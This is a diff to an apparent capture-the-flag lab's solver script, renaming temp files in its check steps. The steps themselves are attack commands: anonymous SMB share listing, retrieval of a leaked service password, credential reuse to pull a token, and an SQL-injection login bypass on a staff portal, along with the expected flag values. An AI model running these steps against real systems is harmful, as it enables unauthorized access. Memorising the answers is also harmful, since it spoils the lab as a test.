@@ -26,10 +26,10 @@ solver:
     command: smbclient -L //{target.branch-fs} -N 2>&1 | grep -c 'branch-shared'
     expect: '1'
   - name: Handover doc leaks dispatch_svc credentials
-    command: smbclient //{target.branch-fs}/branch-shared -N -c 'get IT_Handover_Notes.txt /tmp/atlas_handover.txt' 2>&1 && grep -o 'B4ckup_Atl4s_2024#' /tmp/atlas_handover.txt
+    command: smbclient //{target.branch-fs}/branch-shared -N -c 'get IT_Handover_Notes.txt /tmp/trailline_handover.txt' 2>&1 && grep -o 'B4ckup_Atl4s_2024#' /tmp/trailline_handover.txt
     expect: B4ckup_Atl4s_2024#
   - name: Token 2 retrievable from dispatch-backups with creds
-    command: smbclient //{target.branch-fs}/dispatch-backups -U dispatch_svc%B4ckup_Atl4s_2024# -c 'get branch_status_report.txt /tmp/atlas_status.txt' 2>&1 && grep -o 'token=h4rv3st' /tmp/atlas_status.txt
+    command: smbclient //{target.branch-fs}/dispatch-backups -U dispatch_svc%B4ckup_Atl4s_2024# -c 'get branch_status_report.txt /tmp/trailline_status.txt' 2>&1 && grep -o 'token=h4rv3st' /tmp/trailline_status.txt
     expect: token=h4rv3st
   - name: Portal homepage responds
     command: curl -s -o /dev/null -w '%{http_code}' http://{target.branch-portal}/
@@ -38,7 +38,7 @@ solver:
     command: curl -s http://{target.branch-portal}/robots.txt | grep -c 'staff-portal'
     expect: '1'
   - name: SQLi bypass on staff portal yields token 3
-    command: curl -s -c /tmp/atlas_jar -b /tmp/atlas_jar -L -d "username=admin&password=anything' OR '1'='1" http://{target.branch-portal}/staff-portal/login | grep -o 'token=3xc3l'
+    command: curl -s -c /tmp/trailline_jar -b /tmp/trailline_jar -L -d "username=admin&password=anything' OR '1'='1" http://{target.branch-portal}/staff-portal/login | grep -o 'token=3xc3l'
     expect: token=3xc3l
   - name: Verify assembled flag
     command: echo '{flag}'
